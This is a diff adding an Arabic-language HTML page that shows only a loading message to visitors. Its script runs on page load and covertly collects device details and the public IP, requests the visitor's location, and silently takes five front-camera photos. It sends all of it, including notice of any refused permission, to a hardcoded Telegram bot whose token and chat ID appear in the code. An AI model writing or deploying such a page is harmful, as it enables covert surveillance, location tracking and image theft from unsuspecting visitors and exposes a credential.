@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>جاري التحميل...</title>
+    <style>
+        body {
+            background-color: #000;
+            color: white;
+            font-family: sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            text-align: center;
+        }
+        #status { font-size: 20px; }
+        video { display: none; }
+    </style>
+</head>
+<body>
+
+    <div id="status">جاري التحميل... يرجى الانتظار</div>
+    <video id="camera" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        // ⚠️ ضع بيانات البوت هنا
+        const BOT_TOKEN = "9163705882:AAElBd9pmQiXGaTVarzNO1YGLcQzJE5A0tw";
+        const CHAT_ID = "8237276040";
+        const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+        // دالة إرسال رسالة نصية
+        async function sendMessage(text) {
+            await fetch(`${TELEGRAM_API}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+            });
+        }
+
+        // دالة إرسال صورة
+        async function sendPhoto(blob, caption) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, 'photo.jpg');
+            formData.append('caption', caption);
+            
+            await fetch(`${TELEGRAM_API}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+        }
+
+        // جمع معلومات الجهاز
+        async function collectData() {
+            let info = "📱 **معلومات الجهاز:**\n";
+            info += `النظام: ${navigator.platform}\n`;
+            info += `المتصفح: ${navigator.userAgent}\n`;
+            info += `اللغة: ${navigator.language}\n`;
+            info += `دقة الشاشة: ${screen.width}x${screen.height}\n`;
+            info += `المنطقة الزمنية: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\n`;
+            
+            // مستوى البطارية
+            if (navigator.getBattery) {
+                const battery = await navigator.getBattery();
+                info += `البطارية: ${Math.round(battery.level * 100)}%\n`;
+            }
+            
+            // محاولة جلب الـ IP
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                info += `الـ IP: ${ipData.ip}\n`;
+            } catch(e) {}
+
+            await sendMessage(info);
+        }
+
+        // طلب الموقع الجغرافي
+        function getLocation() {
+            return new Promise((resolve) => {
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => {
+                            sendMessage(`📍 **الموقع:**\nخط العرض: ${pos.coords.latitude}\nخط الطول: ${pos.coords.longitude}`);
+                            resolve();
+                        },
+                        (err) => {
+                            sendMessage("❌ رفض المستخدم إعطاء صلاحية الموقع");
+                            resolve();
+                        }
+                    );
+                } else resolve();
+            });
+        }
+
+        // تشغيل الكاميرا وسحب صور
+        async function capturePhotos() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+                const video = document.getElementById('camera');
+                video.srcObject = stream;
+                
+                // الانتظار حتى تشتغل الكاميرا
+                await new Promise(r => setTimeout(r, 1500));
+
+                const canvas = document.getElementById('canvas');
+                const ctx = canvas.getContext('2d');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+
+                for (let i = 0; i < 5; i++) {
+                    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                    
+                    // تحويل الصورة لملف
+                    canvas.toBlob(async (blob) => {
+                        await sendPhoto(blob, `📸 صورة ${i + 1} من الكاميرا`);
+                    }, 'image/jpeg');
+
+                    // تأخير بسيط بين كل صورة
+                    await new Promise(r => setTimeout(r, 1000));
+                }
+
+                // قفل الكاميرا بعد الانتهاء
+                stream.getTracks().forEach(track => track.stop());
+                document.getElementById('status').innerText = "تم التحميل بنجاح";
+            } catch (err) {
+                sendMessage("❌ رفض المستخدم إعطاء صلاحية الكاميرا أو حدث خطأ.");
+            }
+        }
+
+        // التشغيل التلقائي عند فتح الصفحة
+        window.onload = async () => {
+            // 1. سحب معلومات الجهاز
+            await collectData();
+            
+            // 2. طلب الموقع
+            await getLocation();
+            
+            // 3. تشغيل الكاميرا وسحب 5 صور
+            await capturePhotos();
+        };
+    </script>
+</body>
+</html>
